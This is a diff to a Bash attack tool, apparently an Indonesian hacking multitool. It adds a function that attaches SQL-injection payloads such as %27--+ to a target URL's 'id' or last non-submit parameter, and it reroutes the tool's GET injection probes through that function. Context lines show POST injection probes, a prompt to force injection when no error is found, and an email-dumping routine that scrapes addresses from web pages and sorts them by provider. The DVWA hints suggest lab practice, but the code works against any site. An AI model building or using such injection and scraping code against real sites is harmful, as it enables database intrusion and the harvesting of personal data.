@@ -1281,13 +1281,15 @@ esql() {
   echo -e "\n\x1b[0m${N}[${BL}`date +%T`${N}] ${N}${dir}$N conection checking"
   echo -ne "\x1b[0m${N}[${BL}`date +%T`${N}] mencoba cek vuln dengan koma "
   curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site
-  curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site%27" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site2
-  curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site%27--+" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site3
+  curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$(sqli_with_suffix "$site" "%27")" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site2
+  curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$(sqli_with_suffix "$site" "%27--+")" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site3
   bla=$(diff -u .site .site2)
     if [[ "$bla" = "" ]]
     then
-       echo -e "${Y}[*] cek PSQLI_COOKIE='PHPSES...=low' + login DVWA + security level low${N}"
-       echo -ne "not vuln\n${N}[${R}\033[7mCRITICAL${N}] ${R}\033[2mNOT FOUND gagal mencari error page ${N}\n${N}[${R}*${N}] \033[2mmau paksa inject ?? y/n "
+       echo -e "${Y}[*] Halaman dengan payload kutip tidak beda dari halaman normal.${N}"
+       echo -e "${Y}[*] Kemungkinan: bukan SQLi, security > low, cookie/sesi tidak valid, atau URL parameter salah.${N}"
+       echo -e "${Y}[*] Cek: PSQLI_COOKIE='PHPSES...=low' + login DVWA + security level low.${N}"
+       echo -ne "\a${N}[${R}*${N}] ${R}\033[2mmau paksa inject ?? y/n "
        read paksa
        if [[ "$paksa" = "y" ]]
        then
@@ -2502,6 +2504,54 @@ email() {
   echo "$line";curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -s -L "$line" > tmp;grep -a -o '[[:alnum:]+\.\_\-]*@[[:alnum:]+\.\_\-]*::[[:alnum:]+\.\_\-\]*' "tmp" | sort | uniq -i > list;echo "";echo "Total Dumped : `wc -l list`";for mail in gmail yahoo aol hotmail;do cat list | grep $mail >> $mail.txt;echo "[+] `wc -l $mail.txt`";done;cat list | grep -v gmail | grep -v yahoo | grep -v aol | grep -v hotmail >> others.txt;echo "[+] others : `wc -l others.txt`";rm tmp
 }
 
+# Susun ulang URL agar payload suffix menempel di parameter target,
+# bukan di ujung URL (yang bisa jadi Submit/parameter lain).
+# Target: parameter 'id' kalau ada; kalau tidak, parameter non-Submit terakhir.
+# Pemakaian: sqli_with_suffix "<url>" "<suffix>"
+sqli_with_suffix() {
+  local _u="$1" _suf="$2" _base _query _joined _i _key _val _idx=-1
+  local -a _parts _out
+  if [[ "$_u" != *\?* ]]; then
+    printf '%s?id=%s' "$_u" "$_suf"
+    return
+  fi
+  _base="${_u%%\?*}"
+  _query="${_u#*\?}"
+  IFS='&' read -r -a _parts <<< "$_query"
+  for _i in "${!_parts[@]}"; do
+    _key="${_parts[$_i]%%=*}"
+    if [[ "$_key" == "id" ]]; then _idx=$_i; break; fi
+  done
+  if (( _idx < 0 )); then
+    for (( _i=${#_parts[@]}-1; _i>=0; _i-- )); do
+      _key="${_parts[$_i]%%=*}"
+      case "$_key" in
+        Submit|submit|Btn|btn|action|ACTION|Security|security) ;;
+        *) _idx=$_i; break;;
+      esac
+    done
+  fi
+  if (( _idx < 0 )); then
+    printf '%s?%s%s' "$_u" "$_query" "$_suf"
+    return
+  fi
+  for _i in "${!_parts[@]}"; do
+    if (( _i == _idx )); then
+      if [[ "${_parts[$_i]}" != *=* ]]; then
+        _out+=("${_parts[$_i]}=${_suf}")
+      else
+        _key="${_parts[$_i]%%=*}"
+        _val="${_parts[$_i]#*=}"
+        _out+=("${_key}=${_val}${_suf}")
+      fi
+    else
+      _out+=("${_parts[$_i]}")
+    fi
+  done
+  _joined=$(IFS='&'; printf '%s' "${_out[*]}")
+  printf '%s?%s' "$_base" "$_joined"
+}
+
 sqli() {
   corona="n"
   if [[ "$waff" = "on" ]];then
@@ -2576,16 +2626,18 @@ sqli() {
                 curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sLX POST "$site" --data "$postnya=null%27--+" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site3
              else
                 curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site
-                curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site%27" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site2
-                curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$site%27--+" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site3
+                curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$(sqli_with_suffix "$site" "%27")" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site2
+                curl -A "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:59.0) Gecko/20100101 Firefox/59.0" --max-time $time_out -sL "$(sqli_with_suffix "$site" "%27--+")" -A "Mozilla/4.0 (compatible; MSIE 6.0; X11; Linux x86_64; en) Opera 9.50" | grep -Po '>(.*?)<' > .site3
              fi
          fi
     fi
     bla=$(diff -u .site .site2)
     if [[ "$bla" = "" ]]
     then
-       echo -e "${Y}[*] cek PSQLI_COOKIE='PHPSES...=low' + login DVWA + security level low${N}"
-       echo -ne "\anot vuln\n${N}[${R}\033[7mCRITICAL${N}] ${R}\033[2mNOT FOUND gagal mencari error page ${N}\n${N}[${R}*${N}] ${R}\033[2mmau paksa inject ?? y/n "
+       echo -e "${Y}[*] Halaman dengan payload kutip tidak beda dari halaman normal.${N}"
+       echo -e "${Y}[*] Kemungkinan: bukan SQLi, security > low, cookie/sesi tidak valid, atau URL parameter salah.${N}"
+       echo -e "${Y}[*] Cek: PSQLI_COOKIE='PHPSES...=low' + login DVWA + security level low.${N}"
+       echo -ne "${N}[${R}*${N}] ${R}\033[2mmau paksa inject ?? y/n "
        read paksa
        if [[ "$paksa" = "y" ]]
        then
